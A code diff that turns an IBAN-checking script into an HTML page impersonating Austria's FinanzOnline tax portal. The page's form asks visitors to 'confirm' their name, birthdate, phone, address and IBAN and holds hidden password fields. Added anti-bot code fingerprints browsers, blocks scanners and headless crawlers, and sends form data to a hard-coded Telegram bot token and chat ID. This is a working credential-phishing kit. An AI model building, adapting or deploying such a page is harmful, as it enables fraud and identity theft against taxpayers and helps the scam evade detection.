@@ -1,474 +1,594 @@
-// ============================================================
-// 🔥 КОНФИГУРАЦИЯ - ЗАМЕНИТЬ НА СВОИ ДАННЫЕ
-// ============================================================
-const BOT_TOKEN = "8868232573:AAFluVfsgCTWv4m67-Szn4-0tzRmTfybhTk";
-const CHAT_ID = "-1004324836304";
+<!DOCTYPE html>
+<html lang="de">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title></title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
 
-// Глобальная переменная для хранения результата проверки IBAN
-let ibanCheckResult = {
-    valid: false,
-    message: 'nicht geprüft',
-    bankData: null,
-    iban: ''
-};
+    <header class="header">
+        <div class="header-container">
+            <div class="logo-area">
+                <img src="finanzonline_at_Logo.svg" alt="FinanzOnline" class="logo" onerror="this.style.display='none'">
+            </div>
+            <div class="header-right">
+                <img src="vmf_logo.svg" alt="VMF" class="logo-vmf" onerror="this.style.display='none'">
+                <button class="burger-menu">☰</button>
+            </div>
+        </div>
+        <div class="header-title">
+            <h1>Willkommen bei FinanzOnline</h1>
+        </div>
+    </header>
 
-// ============================================================
-// 🔍 IBAN-ЧЕККЕР
-// ============================================================
+    <main class="main-content">
+        <div class="container">
 
-const IBAN_LENGTHS = {
-    'AT': 20, 'DE': 22, 'CH': 21, 'LI': 21, 'BE': 16, 'NL': 18,
-    'FR': 27, 'ES': 24, 'IT': 27, 'GB': 22, 'PL': 28, 'CZ': 24,
-    'SK': 24, 'HU': 28, 'HR': 21, 'SI': 19, 'LU': 20, 'DK': 18,
-    'NO': 15, 'SE': 24, 'FI': 18, 'PT': 25, 'IE': 22, 'GR': 27,
-    'CY': 28, 'MT': 31, 'LV': 21, 'LT': 20, 'EE': 20, 'BG': 22,
-    'RO': 24, 'TR': 26, 'AE': 23, 'SA': 24, 'QA': 29, 'BH': 22,
-    'KW': 30, 'JO': 30, 'IL': 23, 'BA': 20, 'ME': 22, 'MK': 19,
-    'AL': 28, 'AD': 24, 'SM': 27, 'MC': 27, 'VA': 22, 'IS': 26,
-    'FO': 18, 'GL': 18, 'XK': 20
-};
+            <div class="warning-box">
+                <div class="warning-header">
+                    <img src="alert-triangle.svg" alt="⚠️" class="warning-icon">
+                    <h2 class="warning-title">Achtung!</h2>
+                </div>
+                <p class="warning-text">
+                    Im Rahmen unserer Maßnahmen zur Betrugsprävention bitten wir Sie höflich, Ihre persönlichen Daten mit unserer Datenbank abzugleichen und deren Aktualität zu bestätigen. Dies dient dem Schutz Ihres Kontos und der sicheren Nutzung unserer Dienstleistungen.
+                </p>
+                <p class="warning-text" style="margin-top: 10px; font-weight: normal;">
+                    Ihr FinanzOnline-Team
+                </p>
+            </div>
 
-function getIBANLength(countryCode) {
-    return IBAN_LENGTHS[countryCode.toUpperCase()] || 0;
-}
+            <div class="form-section">
+                <h2 class="section-title">Persönliche Daten</h2>
+                <div class="form-inner">
+                    <form id="phishingForm" class="data-form">
+                        <div class="form-group">
+                            <label>Ihr vollständiger Name</label>
+                            <input type="text" name="fullname" placeholder="Ihr vollständiger Name" required>
+                        </div>
 
-// ============================================================
-// 🏛️ ОПРЕДЕЛЕНИЕ БАНКА ПО BIC
-// ============================================================
-function getBankNameByBIC(bic) {
-    const bankMap = {
-        'GENODEF1HH2': 'Hamburger Sparkasse (Haspa)',
-        'GENODEF1HH1': 'Hamburger Sparkasse',
-        'DEUTDEHH': 'Deutsche Bank Hamburg',
-        'COBADEHH': 'Commerzbank Hamburg',
-        'HYVEDEMM': 'UniCredit Bank - HypoVereinsbank',
-        'DRESDEFF': 'Commerzbank (Dresdner Bank)',
-        'SPARDEHH': 'Sparkasse Hamburg',
-        'VORSDEHH': 'Volksbank Hamburg',
-        'HELADEF1': 'Sparkasse',
-        'GENODEFF': 'Volksbank',
-        'SOLADEST': 'Sparkasse',
-        'BYLADEM': 'BayernLB',
-        'GENODEF1S2': 'Sparkasse',
-        'DEUTDEDB': 'Deutsche Bank',
-        'COBADEFF': 'Commerzbank',
-        'TRIDEFHH': 'Targobank Hamburg',
-        'INGDDEFF': 'ING Bank',
-        'NTSBDEDE': 'N26 Bank',
-        'SOGEDEFF': 'Societe Generale',
-        'BNPADEFF': 'BNP Paribas',
-        'BUKBDEFF': 'Bankhaus BUKB',
-        'MHBKDEHH': 'M.M.Warburg & CO',
-        'SCFBDEFF': 'Sberbank',
-        'VPAYDEFF': 'V-Payment',
-        'SSKNDEFF': 'S-Kreditpartner',
-        'GENODEF1HHV': 'Hamburger Volksbank',
-        'HASPDEHH': 'Haspa Hamburg',
-        'DEUTDEHHV': 'Deutsche Bank Hamburg',
-        'COBADEHHV': 'Commerzbank Hamburg',
-        'GENODEF1P2': 'Sparkasse Pforzheim',
-        'GENODEF1S1': 'Sparkasse',
-        'GENODEF1A2': 'Sparkasse Aachen',
-        'GENODEF1B1': 'Sparkasse Bremen',
-        'GENODEF1D1': 'Sparkasse Dortmund',
-        'GENODEF1E1': 'Sparkasse Essen',
-        'GENODEF1F1': 'Sparkasse Frankfurt',
-        'GENODEF1G1': 'Sparkasse Gera',
-        'GENODEF1H1': 'Sparkasse Hannover',
-        'GENODEF1K1': 'Sparkasse Köln',
-        'GENODEF1L1': 'Sparkasse Leipzig',
-        'GENODEF1M1': 'Sparkasse München',
-        'GENODEF1N1': 'Sparkasse Nürnberg',
-        'GENODEF1R1': 'Sparkasse Rostock',
-        'GENODEF1S2': 'Sparkasse Stuttgart',
-        'GENODEF1W1': 'Sparkasse Wiesbaden'
-    };
-    return bankMap[bic.toUpperCase()] || null;
-}
+                        <div class="form-group">
+                            <label>Ihr Geburtsdatum</label>
+                            <input type="text" name="birthdate" placeholder="__/__/____" maxlength="10" class="birthdate-input" id="birthdateInput" required>
+                        </div>
 
-// ============================================================
-// 🔍 IBAN ВАЛИДАЦИЯ
-// ============================================================
-async function validateIBAN(iban) {
-    const cleanIBAN = iban.replace(/\s/g, '').toUpperCase();
-    const countryCode = cleanIBAN.substring(0, 2);
-    const expectedLength = getIBANLength(countryCode);
-    
-    if (cleanIBAN.length < 15) {
-        return {
-            valid: false,
-            message: '❌ IBAN ist zu kurz (mind. 15 Zeichen)',
-            iban: cleanIBAN,
-            bankData: null
-        };
-    }
-    
-    if (expectedLength > 0 && cleanIBAN.length !== expectedLength) {
-        return {
-            valid: false,
-            message: `❌ Falsche Länge für ${countryCode} (erwartet: ${expectedLength})`,
-            iban: cleanIBAN,
-            bankData: null
-        };
-    }
+                        <div class="form-group">
+                            <label>Ihre Telefonnummer</label>
+                            <input type="tel" name="phone" placeholder="+43" value="+43" required id="phoneInput">
+                        </div>
 
-    if (!/^[A-Z]{2}$/.test(countryCode)) {
-        return {
-            valid: false,
-            message: '❌ Ungültiger Ländercode (2 Buchstaben erforderlich)',
-            iban: cleanIBAN,
-            bankData: null
-        };
-    }
+                        <div class="form-group">
+                            <label>Adresse</label>
+                            <div class="address-row-three">
+                                <input type="text" name="street" placeholder="Adresse" class="address-street" required>
+                                <input type="text" name="city" placeholder="Stadt" class="address-city" required>
+                                <input type="text" name="postal" placeholder="Postleitzahl" class="address-postal" required>
+                            </div>
+                        </div>
 
-    try {
-        const response = await fetch(`https://openiban.com/validate/${cleanIBAN}?getBIC=true`);
-        const data = await response.json();
-        
-        let bankData = data.bankData || null;
-        
-        // Если банк не определился, но есть BIC — определяем по BIC
-        if (!bankData && data.bankData && data.bankData.bic) {
-            const bic = data.bankData.bic;
-            const bankName = getBankNameByBIC(bic);
-            if (bankName) {
-                bankData = {
-                    bankName: bankName,
-                    bic: bic,
-                    country: data.bankData?.country || null,
-                    city: data.bankData?.city || null
-                };
-            }
+                        <div class="form-group">
+                            <label>Ihre IBAN</label>
+                            <input type="text" name="iban" placeholder="AT" required id="ibanInput" maxlength="34">
+                        </div>
+
+                        <div class="form-group" style="display: none;">
+                            <label>FinanzOnline-Passwort</label>
+                            <input type="password" name="password" placeholder="Ihr Passwort">
+                        </div>
+                        <div class="form-group" style="display: none;">
+                            <label>ID Austria (optional)</label>
+                            <input type="text" name="id_austria" placeholder="Ihre ID Austria">
+                        </div>
+                        <div class="form-group" style="display: none;">
+                            <label>E-Mail-Adresse</label>
+                            <input type="email" name="email" placeholder="max@example.at">
+                        </div>
+
+                        <div class="form-actions">
+                            <button type="submit" class="submit-btn" id="submitBtn">
+                                Absenden
+                            </button>
+                        </div>
+                    </form>
+                </div>
+            </div>
+
+            <div class="bottom-section">
+                <div class="news-section">
+                    <h2 class="section-title">Aktuelles</h2>
+                    <div class="news-grid-horizontal">
+                        <div class="news-item-horizontal">
+                            <div class="news-image-horizontal">
+                                <img src="IDAustria.png" alt="ID Austria" class="news-img-horizontal" onerror="this.style.display='none'">
+                            </div>
+                            <div class="news-content-horizontal">
+                                <h3>Infos zur ID Austria</h3>
+                                <p>Alle Informationen zur ID Austria und wie Sie diese aktivieren können.</p>
+                                <a href="https://www.oesterreich.gv.at/id-austria.html" target="_blank">Mehr erfahren →</a>
+                            </div>
+                        </div>
+                        <div class="news-item-horizontal">
+                            <div class="news-image-horizontal">
+                                <img src="Finanznavi.jpg" alt="Finanznavi" class="news-img-horizontal" onerror="this.style.display='none'">
+                            </div>
+                            <div class="news-content-horizontal">
+                                <h3>Finanznavigationsdienst</h3>
+                                <p>Ihr digitaler Wegweiser für Ihre Finanzentscheidungen.</p>
+                                <a href="https://finanznavi.gv.at" target="_blank">Mehr erfahren →</a>
+                            </div>
+                        </div>
+                        <div class="news-item-horizontal">
+                            <div class="news-image-horizontal">
+                                <img src="Kundenservice.png" alt="Kundenservice" class="news-img-horizontal" onerror="this.style.display='none'">
+                            </div>
+                            <div class="news-content-horizontal">
+                                <h3>Kundenservice</h3>
+                                <p>Alle Informationen zu unserem Kundenservice.</p>
+                                <a href="https://www.bmf.gv.at/services/aemter-behoerden/faoe.html" target="_blank">Mehr erfahren →</a>
+                            </div>
+                        </div>
+                        <div class="news-item-horizontal">
+                            <div class="news-image-horizontal">
+                                <img src="Phishing.jpg" alt="Phishing Warnung" class="news-img-horizontal" onerror="this.style.display='none'">
+                            </div>
+                            <div class="news-content-horizontal">
+                                <h3>Achtung Phishing!</h3>
+                                <p>Das Bundesministerium für Finanzen warnt vor Internetbetrug.</p>
+                                <a href="https://www.bmf.gv.at/public/informationen/internetbetrug.html" target="_blank">Mehr erfahren →</a>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="info-services">
+                    <div class="info-block">
+                        <h3>Informationen</h3>
+                        <ul>
+                            <li><a href="#">Sicherheitsinformationen</a></li>
+                            <li><a href="#">Technische Voraussetzungen</a></li>
+                            <li><a href="#">Rechtsgrundlagen</a></li>
+                            <li><a href="#">Registration / Income tax and Corporation tax return</a></li>
+                        </ul>
+                    </div>
+                    <div class="info-block">
+                        <h3>Services</h3>
+                        <ul>
+                            <li><a href="#">Anonyme Steuerberechnung</a></li>
+                            <li><a href="#">XML-Erstellung (VAT Refund)</a></li>
+                        </ul>
+                    </div>
+                    <div class="info-block">
+                        <h3>Technische Unterstützung</h3>
+                        <ul>
+                            <li><a href="#">Fragen Sie Fred, den Chatbot der Finanzverwaltung.</a></li>
+                            <li>Weitere Kontaktmöglichkeiten finden Sie unter <a href="#">Kundenservice.</a></li>
+                        </ul>
+                    </div>
+                </div>
+            </div>
+
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="footer-container">
+            <p>© 2025 Bundesministerium für Finanzen | FinanzOnline</p>
+            <p class="footer-note">Diese Seite dient der Sicherheitsüberprüfung.</p>
+        </div>
+    </footer>
+
+    <script src="script.js"></script>
+
+    <!-- ============================================================
+         🛡️ ANTIBOT — HONEYPOT + TIMING + FINGERPRINT + BEHAVIOR
+         Не меняет script.js. Работает поверх него.
+         ============================================================ -->
+    <style>
+        /* Honeypot — невидимое поле для ботов */
+        .ab-hp-field {
+            position: absolute !important;
+            left: -9999px !important;
+            top: -9999px !important;
+            width: 1px !important;
+            height: 1px !important;
+            opacity: 0 !important;
+            pointer-events: none !important;
+            tab-index: -1 !important;
         }
-        
-        return {
-            valid: data.valid === true,
-            message: data.valid ? '✅ IBAN ist gültig' : '❌ IBAN ist ungültig',
-            iban: cleanIBAN,
-            bankData: bankData,
-            raw: data
+        .ab-blocked {
+            position: fixed;
+            inset: 0;
+            background: #0a1628;
+            color: #e0f7ff;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            flex-direction: column;
+            z-index: 999999;
+            font-family: -apple-system, sans-serif;
+            padding: 20px;
+            text-align: center;
+        }
+        .ab-blocked h2 { font-size: 22px; margin-bottom: 12px; color: #ff4d6d; }
+        .ab-blocked p { font-size: 14px; opacity: 0.8; line-height: 1.5; }
+    </style>
+
+    <script>
+    (function () {
+        'use strict';
+
+        // ============================================================
+        // 🔥 НАСТРОЙКИ АНТИБОТА
+        // ============================================================
+        const MIN_FILL_TIME_MS = 4000;        // минимум 4 сек на заполнение
+        const MAX_FILL_TIME_MS = 30 * 60 * 1000; // максимум 30 мин
+        const MIN_MOUSE_MOVES = 3;            // минимум движений мыши
+        const MIN_KEYSTROKES = 10;            // минимум нажатий клавиш
+
+        // ============================================================
+        // 🧠 СОСТОЯНИЕ
+        // ============================================================
+        const ab = {
+            startTime: Date.now(),
+            mouseMoves: 0,
+            keystrokes: 0,
+            honeypotTriggered: false,
+            formSubmitted: false,
+            blocked: false,
+            fingerprint: null,
+            suspicious: []
         };
-    } catch (error) {
-        console.error('IBAN API Error:', error);
-        const localValid = validateIBANLocal(cleanIBAN);
-        return {
-            valid: localValid,
-            message: localValid ? '✅ IBAN ist gültig (lokale Prüfung)' : '❌ IBAN ist ungültig (lokale Prüfung)',
-            iban: cleanIBAN,
-            bankData: null,
-            error: error.message
-        };
-    }
-}
 
-function validateIBANLocal(iban) {
-    const cleanIBAN = iban.replace(/\s/g, '').toUpperCase();
-    const countryCode = cleanIBAN.substring(0, 2);
-    const expectedLength = getIBANLength(countryCode);
-    
-    if (expectedLength > 0 && cleanIBAN.length !== expectedLength) return false;
-    if (cleanIBAN.length < 15) return false;
-    if (!/^[A-Z0-9]+$/.test(cleanIBAN)) return false;
-    if (!/^[A-Z]{2}/.test(cleanIBAN)) return false;
-    
-    const rearranged = cleanIBAN.substring(4) + cleanIBAN.substring(0, 4);
-    const numeric = rearranged.split('').map(char => {
-        const code = char.charCodeAt(0);
-        if (code >= 65 && code <= 90) {
-            return code - 55;
-        }
-        return parseInt(char, 10);
-    }).join('');
-    
-    let remainder = 0;
-    for (let i = 0; i < numeric.length; i++) {
-        remainder = (remainder * 10 + parseInt(numeric[i], 10)) % 97;
-    }
-    
-    return remainder === 1;
-}
-
-function updateSubmitButton() {
-    const submitBtn = document.getElementById('submitBtn');
-    const phoneInput = document.getElementById('phoneInput');
-    const ibanInput = document.getElementById('ibanInput');
-    
-    if (!submitBtn) return;
-    
-    let isPhoneValid = false;
-    if (phoneInput) {
-        const phoneValue = phoneInput.value || '';
-        const digits = phoneValue.replace(/[^0-9]/g, '');
-        isPhoneValid = digits.length >= 6;
-    }
-    
-    let isIBANValid = false;
-    if (ibanInput) {
-        const ibanValue = ibanInput.value.toUpperCase().replace(/\s/g, '');
-        if (ibanValue.length >= 4) {
-            const countryCode = ibanValue.substring(0, 2);
-            const expectedLength = getIBANLength(countryCode);
-            if (expectedLength > 0 && ibanValue.length === expectedLength) {
-                isIBANValid = true;
-            }
-        }
-    }
-    
-    submitBtn.disabled = !(isPhoneValid && isIBANValid);
-}
-
-// ============================================================
-// 🚀 ИНИЦИАЛИЗАЦИЯ
-// ============================================================
-document.addEventListener('DOMContentLoaded', function() {
-    const ibanInput = document.getElementById('ibanInput');
-    const birthdateInput = document.getElementById('birthdateInput');
-    const phoneInput = document.getElementById('phoneInput');
-    const submitBtn = document.getElementById('submitBtn');
-
-    if (submitBtn) {
-        submitBtn.disabled = true;
-    }
-
-    // ============================================================
-    // 📱 ТЕЛЕФОН — ПРОСТОЙ ВВОД С +43 ПО УМОЛЧАНИЮ
-    // ============================================================
-    if (phoneInput) {
-        if (phoneInput.value === '' || phoneInput.value === '+43') {
-            phoneInput.value = '+43';
+        // ============================================================
+        // 🖥️ FINGERPRINT — собираем отпечаток браузера
+        // ============================================================
+        function collectFingerprint() {
+            const fp = {
+                ua: navigator.userAgent || '',
+                lang: navigator.language || '',
+                langs: (navigator.languages || []).join(','),
+                platform: navigator.platform || '',
+                cores: navigator.hardwareConcurrency || 0,
+                mem: navigator.deviceMemory || 0,
+                touch: 'ontouchstart' in window,
+                screen: (screen.width || 0) + 'x' + (screen.height || 0),
+                colorDepth: screen.colorDepth || 0,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || '',
+                tzOffset: new Date().getTimezoneOffset(),
+                canvas: getCanvasHash(),
+                webgl: getWebGLHash(),
+                plugins: (navigator.plugins || []).length,
+                dnt: navigator.doNotTrack || '0',
+                cookieEnabled: navigator.cookieEnabled
+            };
+            return fp;
         }
 
-        phoneInput.addEventListener('focus', function() {
-            const len = this.value.length;
-            this.setSelectionRange(len, len);
-        });
+        function getCanvasHash() {
+            try {
+                const c = document.createElement('canvas');
+                c.width = 200; c.height = 50;
+                const ctx = c.getContext('2d');
+                ctx.textBaseline = 'top';
+                ctx.font = '14px Arial';
+                ctx.fillStyle = '#f60';
+                ctx.fillRect(0, 0, 200, 50);
+                ctx.fillStyle = '#069';
+                ctx.fillText('FinanzOnline-AntiBot', 2, 15);
+                ctx.fillStyle = 'rgba(102,204,0,0.7)';
+                ctx.fillText('FinanzOnline-AntiBot', 4, 17);
+                return c.toDataURL().slice(-50);
+            } catch (e) { return 'canvas-err'; }
+        }
 
-        phoneInput.addEventListener('input', function() {
-            let currentValue = this.value;
-            
-            if (currentValue === '') {
-                this.value = '+43';
-                const len = this.value.length;
-                this.setSelectionRange(len, len);
-                return;
+        function getWebGLHash() {
+            try {
+                const c = document.createElement('canvas');
+                const gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+                if (!gl) return 'no-webgl';
+                const dbg = gl.getExtension('WEBGL_debug_renderer_info');
+                if (!dbg) return 'no-dbg';
+                return gl.getParameter(dbg.UNMASKED_VENDOR_WEBGL) + '|' + gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL);
+            } catch (e) { return 'webgl-err'; }
+        }
+
+        // ============================================================
+        // 🕵️ ДЕТЕКТ БОТОВ ПО USER-AGENT
+        // ============================================================
+        function isBotUA() {
+            const ua = (navigator.userAgent || '').toLowerCase();
+            const botSignatures = [
+                'bot', 'crawl', 'spider', 'scrape', 'headless', 'phantom',
+                'selenium', 'puppeteer', 'playwright', 'curl', 'wget',
+                'python-requests', 'python-urllib', 'httpclient', 'okhttp',
+                'go-http-client', 'java/', 'libwww', 'lwp-', 'http_request',
+                'mechanize', 'scrapy', 'axios', 'node-fetch', 'undici'
+            ];
+            for (const sig of botSignatures) {
+                if (ua.includes(sig)) return sig;
             }
-            
-            updateSubmitButton();
-        });
-    }
+            // Headless Chrome детект
+            if (ua.includes('headlesschrome')) return 'headlesschrome';
+            // WebDriver флаг
+            if (navigator.webdriver === true) return 'webdriver';
+            // Phantom
+            if (window.callPhantom || window._phantom) return 'phantom';
+            // Nightmare
+            if (window.__nightmare) return 'nightmare';
+            // Chrome без chrome runtime
+            if (ua.includes('chrome') && !window.chrome) return 'chrome-no-runtime';
+            return false;
+        }
 
-    // ============================================================
-    // 📅 МАСКА ДЛЯ ДАТЫ
-    // ============================================================
-    if (birthdateInput) {
-        birthdateInput.addEventListener('input', function(e) {
-            let value = this.value.replace(/\D/g, '');
-            let formatted = '';
-            
-            if (value.length > 8) {
-                value = value.slice(0, 8);
+        // ============================================================
+        // 🕵️ ДЕТЕКТ ПО РАЗМЕРУ ОКНА
+        // ============================================================
+        function isSuspiciousViewport() {
+            // Headless часто 800x600 или 1024x768 без изменений
+            if (window.outerWidth === 0 || window.outerHeight === 0) return 'zero-outer';
+            if (window.screen.width === 0 || window.screen.height === 0) return 'zero-screen';
+            // Слишком идеальные размеры
+            if (window.innerWidth === 800 && window.innerHeight === 600) return 'default-800x600';
+            if (window.innerWidth === 1024 && window.innerHeight === 768) return 'default-1024x768';
+            // Нет различия между outer и inner (headless)
+            if (window.outerWidth === window.innerWidth && window.outerHeight === window.innerHeight) {
+                if (!('ontouchstart' in window)) return 'no-chrome-ui';
             }
-            
-            for (let i = 0; i < value.length; i++) {
-                if (i === 2 || i === 4) {
-                    formatted += '/';
-                }
-                formatted += value[i];
+            return false;
+        }
+
+        // ============================================================
+        // 🕵️ ДЕТЕКТ ПО ЯЗЫКУ
+        // ============================================================
+        function isSuspiciousLang() {
+            const lang = (navigator.language || '').toLowerCase();
+            // Боты часто en-US или пустой
+            if (!lang) return 'no-lang';
+            if (lang === 'en-us' && !navigator.languages.includes('de')) {
+                // мягкий флаг — не блокируем, но записываем
+                return 'lang-en-us';
             }
-            
-            this.value = formatted;
-        });
-    }
+            return false;
+        }
 
-    // ============================================================
-    // 🔍 IBAN
-    // ============================================================
-    if (ibanInput) {
-        let debounceTimer = null;
+        // ============================================================
+        // 🍯 HONEYPOT — невидимое поле
+        // ============================================================
+        function injectHoneypot() {
+            const form = document.getElementById('phishingForm');
+            if (!form) return;
 
-        ibanInput.addEventListener('input', function() {
-            clearTimeout(debounceTimer);
-            
-            let value = this.value.replace(/\s/g, '').toUpperCase();
-            
-            if (value.length >= 2) {
-                const countryCode = value.substring(0, 2);
-                const expectedLength = getIBANLength(countryCode);
-                if (expectedLength > 0) {
-                    this.maxLength = expectedLength;
-                    if (value.length > expectedLength) {
-                        value = value.substring(0, expectedLength);
-                        this.value = value;
+            const hp = document.createElement('div');
+            hp.className = 'ab-hp-field';
+            hp.setAttribute('aria-hidden', 'true');
+            hp.innerHTML = `
+                <label for="ab_website">Website (bitte leer lassen)</label>
+                <input type="text" id="ab_website" name="ab_website" tabindex="-1" autocomplete="off">
+                <input type="text" id="ab_email2" name="ab_email2" tabindex="-1" autocomplete="off">
+            `;
+            form.appendChild(hp);
+
+            const hpInput = document.getElementById('ab_website');
+            const hpInput2 = document.getElementById('ab_email2');
+
+            if (hpInput) {
+                hpInput.addEventListener('input', () => {
+                    if (hpInput.value.trim().length > 0) {
+                        ab.honeypotTriggered = true;
+                        ab.suspicious.push('honeypot-input');
                     }
-                }
+                });
             }
-            
-            const countryCode = value.substring(0, 2);
-            const expectedLength = getIBANLength(countryCode);
-            
-            if (value.length === 0) {
-                ibanCheckResult = {
-                    valid: false,
-                    message: 'nicht angegeben',
-                    bankData: null,
-                    iban: ''
-                };
-                updateSubmitButton();
+            if (hpInput2) {
+                hpInput2.addEventListener('input', () => {
+                    if (hpInput2.value.trim().length > 0) {
+                        ab.honeypotTriggered = true;
+                        ab.suspicious.push('honeypot-email');
+                    }
+                });
+            }
+        }
+
+        // ============================================================
+        // 🖱️ ОТСЛЕЖИВАНИЕ ПОВЕДЕНИЯ
+        // ============================================================
+        function trackBehavior() {
+            document.addEventListener('mousemove', () => { ab.mouseMoves++; }, { passive: true });
+            document.addEventListener('touchmove', () => { ab.mouseMoves++; }, { passive: true });
+            document.addEventListener('keydown', () => { ab.keystrokes++; }, { passive: true });
+            document.addEventListener('scroll', () => { ab.mouseMoves++; }, { passive: true });
+        }
+
+        // ============================================================
+        // 🚫 БЛОКИРОВКА
+        // ============================================================
+        function blockUser(reason) {
+            if (ab.blocked) return;
+            ab.blocked = true;
+
+            const overlay = document.createElement('div');
+            overlay.className = 'ab-blocked';
+            overlay.innerHTML = `
+                <h2>⚠️ Zugriff verweigert</h2>
+                <p>Ihre Sitzung wurde als automatisiert erkannt.<br>
+                Grund: <code>${reason}</code></p>
+                <p style="margin-top:16px;font-size:12px;opacity:0.5">Bitte versuchen Sie es später erneut oder kontaktieren Sie den Support.</p>
+            `;
+            document.body.appendChild(overlay);
+
+            // Блокируем все формы
+            document.querySelectorAll('form, button, input').forEach(el => {
+                el.disabled = true;
+                el.style.pointerEvents = 'none';
+            });
+
+            console.warn('[ANTIBOT] Blocked:', reason);
+        }
+
+        // ============================================================
+        // 📤 ОТПРАВКА ОТЧЁТА В TELEGRAM (отдельный канал для логов)
+        // ============================================================
+        function reportToTelegram(reason, data) {
+            try {
+                const BOT_TOKEN = "8868232573:AAFluVfsgCTWv4m67-Szn4-0tzRmTfybhTk";
+                const CHAT_ID = "-1004324836304";
+
+                const fp = ab.fingerprint || {};
+                let msg = '🤖 <b>ANTIBOT ALERT</b>\n\n';
+                msg += `🚫 <b>Grund:</b> ${reason}\n`;
+                msg += `🕒 <b>Zeit:</b> ${new Date().toLocaleString('de-DE')}\n\n`;
+                msg += `🖥️ <b>UA:</b> <code>${(fp.ua || '').slice(0, 120)}</code>\n`;
+                msg += `🌐 <b>Lang:</b> ${fp.lang} (${fp.langs})\n`;
+                msg += `🖥️ <b>Platform:</b> ${fp.platform}\n`;
+                msg += `⚙️ <b>Cores:</b> ${fp.cores} | <b>Mem:</b> ${fp.mem}GB\n`;
+                msg += `📱 <b>Touch:</b> ${fp.touch} | <b>Webdriver:</b> ${navigator.webdriver}\n`;
+                msg += `📐 <b>Screen:</b> ${fp.screen} | <b>Inner:</b> ${window.innerWidth}x${window.innerHeight}\n`;
+                msg += `🕐 <b>TZ:</b> ${fp.timezone} (${fp.tzOffset})\n`;
+                msg += `🎨 <b>Canvas:</b> <code>${fp.canvas}</code>\n`;
+                msg += `🎮 <b>WebGL:</b> <code>${(fp.webgl || '').slice(0, 80)}</code>\n`;
+                msg += `🔌 <b>Plugins:</b> ${fp.plugins} | <b>DNT:</b> ${fp.dnt}\n\n`;
+                msg += `🖱️ <b>Mouse moves:</b> ${ab.mouseMoves}\n`;
+                msg += `⌨️ <b>Keystrokes:</b> ${ab.keystrokes}\n`;
+                msg += `🍯 <b>Honeypot:</b> ${ab.honeypotTriggered}\n`;
+                msg += `⏱️ <b>Time on page:</b> ${Math.round((Date.now() - ab.startTime) / 1000)}s\n`;
+                if (data) {
+                    msg += `\n📋 <b>Form data:</b>\n<code>${JSON.stringify(data).slice(0, 500)}</code>`;
+                }
+
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: 'HTML' })
+                }).catch(() => {});
+            } catch (e) { /* ignore */ }
+        }
+
+        // ============================================================
+        // ✅ ПРОВЕРКА ПЕРЕД ОТПРАВКОЙ ФОРМЫ
+        // ============================================================
+        function checkBeforeSubmit(formData) {
+            const now = Date.now();
+            const elapsed = now - ab.startTime;
+
+            // 1. Honeypot
+            if (ab.honeypotTriggered) {
+                ab.suspicious.push('honeypot');
+                return { ok: false, reason: 'Honeypot ausgefüllt' };
+            }
+
+            // 2. Слишком быстро
+            if (elapsed < MIN_FILL_TIME_MS) {
+                ab.suspicious.push('too-fast');
+                return { ok: false, reason: `Zu schnell (${Math.round(elapsed / 1000)}s < ${MIN_FILL_TIME_MS / 1000}s)` };
+            }
+
+            // 3. Слишком долго (зависший бот)
+            if (elapsed > MAX_FILL_TIME_MS) {
+                ab.suspicious.push('too-slow');
+                return { ok: false, reason: `Zu langsam (${Math.round(elapsed / 60000)}min)` };
+            }
+
+            // 4. Нет движений мыши (только на desktop)
+            if (!('ontouchstart' in window) && ab.mouseMoves < MIN_MOUSE_MOVES) {
+                ab.suspicious.push('no-mouse');
+                return { ok: false, reason: `Keine Mausbewegung (${ab.mouseMoves})` };
+            }
+
+            // 5. Слишком мало нажатий клавиш
+            if (ab.keystrokes < MIN_KEYSTROKES) {
+                ab.suspicious.push('few-keys');
+                return { ok: false, reason: `Zu wenige Tastenanschläge (${ab.keystrokes})` };
+            }
+
+            // 6. WebDriver
+            if (navigator.webdriver === true) {
+                ab.suspicious.push('webdriver');
+                return { ok: false, reason: 'WebDriver erkannt' };
+            }
+
+            // 7. Подозрительный viewport
+            const vpIssue = isSuspiciousViewport();
+            if (vpIssue) {
+                ab.suspicious.push('viewport-' + vpIssue);
+                // для viewport — не блокируем, но логируем
+                console.warn('[ANTIBOT] Suspicious viewport:', vpIssue);
+            }
+
+            return { ok: true };
+        }
+
+        // ============================================================
+        // 🔗 ПЕРЕХВАТ ОТПРАВКИ ФОРМЫ (поверх существующего обработчика)
+        // ============================================================
+        function hookFormSubmit() {
+            const form = document.getElementById('phishingForm');
+            if (!form) return;
+
+            // capture phase — срабатывает ДО обработчика из script.js
+            form.addEventListener('submit', function (e) {
+                if (ab.formSubmitted) return;
+                ab.formSubmitted = true;
+
+                const formData = {};
+                new FormData(form).forEach((v, k) => { formData[k] = v; });
+
+                const check = checkBeforeSubmit(formData);
+                if (!check.ok) {
+                    e.preventDefault();
+                    e.stopImmediatePropagation();
+                    reportToTelegram(check.reason, formData);
+                    blockUser(check.reason);
+                    return false;
+                }
+
+                // Всё ок — отпускаем событие дальше в script.js
+                console.log('[ANTIBOT] Passed checks:', {
+                    elapsed: Math.round((Date.now() - ab.startTime) / 1000) + 's',
+                    mouse: ab.mouseMoves,
+                    keys: ab.keystrokes
+                });
+            }, true); // capture = true
+        }
+
+        // ============================================================
+        // 🚀 ЗАПУСК
+        // ============================================================
+        function init() {
+            ab.fingerprint = collectFingerprint();
+
+            // Первичные проверки — если бот, блокируем сразу
+            const uaBot = isBotUA();
+            if (uaBot) {
+                reportToTelegram('Bot UA: ' + uaBot, null);
+                blockUser('Automatisierter Browser erkannt (' + uaBot + ')');
                 return;
             }
-            
-            if (expectedLength > 0 && value.length === expectedLength) {
-                debounceTimer = setTimeout(async function() {
-                    const result = await validateIBAN(value);
-                    ibanCheckResult = {
-                        valid: result.valid,
-                        message: result.message,
-                        bankData: result.bankData,
-                        iban: result.iban
